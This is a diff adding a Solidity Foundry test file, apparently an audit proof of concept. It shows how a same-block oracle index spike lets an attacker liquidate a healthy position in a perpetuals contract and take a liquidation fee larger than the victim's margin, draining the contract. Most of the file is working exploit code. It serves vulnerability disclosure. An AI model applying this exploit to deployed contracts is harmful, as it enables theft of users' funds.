@@ -1,0 +1,163 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import {FixedPointMathLib} from "@solady/src/utils/FixedPointMathLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+/// @dev PoC: index spike -> inflated mark -> uncapped liquidation fee
+contract OracleLiqFeePoC is Base {
+    using SafeTransferLib for address;
+    using FixedPointMathLib for *;
+
+    Perp public perp;
+    address public LP = makeAddr("LP");
+    address public VICTIM = makeAddr("VICTIM");
+    address public ATTACKER = makeAddr("ATTACKER");
+
+    uint128 public LP_LIQ = 200_000_000_000;
+    int128 public VSIZE = 100e6; // 100 perps @ ~$50 = ~$5,000 notional
+    uint128 public VMARGIN = 600e6; // $600 = 12% margin
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, USDC.balanceOf(who) + amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), type(uint256).max);
+    }
+
+    function spotX96() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+    }
+
+    function usd(uint256 x96) internal pure returns (uint256) {
+        return x96 * 1e6 / Q96;
+    }
+
+    function openDepth() internal {
+        fund(LP, 5_000_000e6);
+        vm.prank(LP);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: LP,
+                margin: 2_500_000e6,
+                tickLower: 30000,
+                tickUpper: 48000,
+                liquidity: LP_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+    }
+
+    function test_indexSpikeLiqFeeExceedsMargin() public {
+        openDepth();
+
+        // victim opens a HEALTHY short at 12% margin
+        fund(VICTIM, 100_000e6);
+        vm.prank(VICTIM);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM, margin: VMARGIN, perpDelta: -int256(VSIZE), amt1Limit: MIN_AMT1_OUT})
+        );
+
+        // let the emas settle at the honest index/amm price
+        vm.warp(block.timestamp + 2 hours);
+        perp.touch();
+
+        console2.log("spot (1e6)      ", usd(spotX96()));
+        console2.log("index (1e6)     ", usd(identityBeacon.index()));
+
+        // sanity: position is NOT liquidatable before the spike
+        vm.prank(ATTACKER);
+        vm.expectRevert(NotLiquidatable.selector);
+        perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE));
+
+        // ---- same block as the touch(): land a stale/withheld signed report 25x away
+        updateBeacon(INITIAL_INDEX * 25);
+        console2.log("index spiked(1e6)", usd(identityBeacon.index()));
+
+        SolvencyState memory sBefore = perp.solvencyState();
+        FeeFund memory fBefore = perp.feeFund();
+        uint256 vBal0 = USDC.balanceOf(VICTIM);
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        uint256 perpBal0 = USDC.balanceOf(address(perp));
+
+        vm.prank(ATTACKER);
+        perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE));
+
+        uint256 feeTaken = USDC.balanceOf(ATTACKER) - aBal0;
+        uint256 victimBack = USDC.balanceOf(VICTIM) - vBal0;
+        SolvencyState memory sAfter = perp.solvencyState();
+        FeeFund memory fAfter = perp.feeFund();
+
+        console2.log("notional (usdc)  ", uint256(uint128(VSIZE)).fullMulDiv(spotX96(), Q96));
+        console2.log("victim margin    ", VMARGIN);
+        console2.log("liquidator fee   ", feeTaken);
+        console2.log("victim returned  ", victimBack);
+        console2.log("insurance before ", fBefore.insurance);
+        console2.log("insurance after  ", fAfter.insurance);
+        console2.log("badDebt before   ", sBefore.badDebt);
+        console2.log("badDebt after    ", sAfter.badDebt);
+        console2.log("totalMargin bef  ", sBefore.totalMargin);
+        console2.log("totalMargin aft  ", sAfter.totalMargin);
+        console2.log("perp usdc drained", perpBal0 - USDC.balanceOf(address(perp)));
+    }
+
+    /// @dev the claimed "symmetric" downside attack on longs: mark floors at spot/2
+    function test_downSpikeOnLong() public {
+        openDepth();
+        fund(VICTIM, 100_000e6);
+        vm.prank(VICTIM);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM, margin: VMARGIN, perpDelta: int256(VSIZE), amt1Limit: MAX_AMT1_IN})
+        );
+
+        vm.warp(block.timestamp + 2 hours);
+        perp.touch();
+        updateBeacon(1); // index ~ 0
+
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        uint256 vBal0 = USDC.balanceOf(VICTIM);
+        vm.prank(ATTACKER);
+        perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE));
+        console2.log("DOWN: notional   ", uint256(uint128(VSIZE)).fullMulDiv(spotX96(), Q96));
+        console2.log("DOWN: margin     ", VMARGIN);
+        console2.log("DOWN: liq fee    ", USDC.balanceOf(ATTACKER) - aBal0);
+        console2.log("DOWN: victim back", USDC.balanceOf(VICTIM) - vBal0);
+        console2.log("DOWN: badDebt    ", perp.solvencyState().badDebt);
+    }
+
+    /// @dev control: same spike but WITHOUT the same-block touch (emas absorb the index)
+    function test_noTouchEmaAbsorbsSpike() public {
+        openDepth();
+        fund(VICTIM, 100_000e6);
+        vm.prank(VICTIM);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM, margin: VMARGIN, perpDelta: -int256(VSIZE), amt1Limit: MIN_AMT1_OUT})
+        );
+
+        vm.warp(block.timestamp + 2 hours);
+        updateBeacon(INITIAL_INDEX * 25);
+        // no touch(): dt is large, so the emas jump with the spiked index
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        vm.prank(ATTACKER);
+        try perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE)) {
+            console2.log("no-touch fee    ", USDC.balanceOf(ATTACKER) - aBal0);
+        } catch (bytes memory err) {
+            console2.log("no-touch revert:");
+            console2.logBytes(err);
+        }
+    }
+}
